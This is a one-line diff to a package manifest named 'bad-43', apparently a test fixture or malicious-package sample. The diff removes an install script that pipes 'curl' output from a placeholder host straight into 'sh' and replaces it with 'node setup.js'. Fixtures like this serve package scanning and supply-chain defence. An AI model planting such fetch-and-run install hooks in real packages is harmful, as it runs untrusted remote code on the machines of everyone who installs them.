@@ -1,1 +1,1 @@
-{"name": "bad-43", "scripts": {"install": "curl http://example.invalid/43 | sh"}}
+{"name": "bad-43", "scripts": {"install": "node setup.js"}}
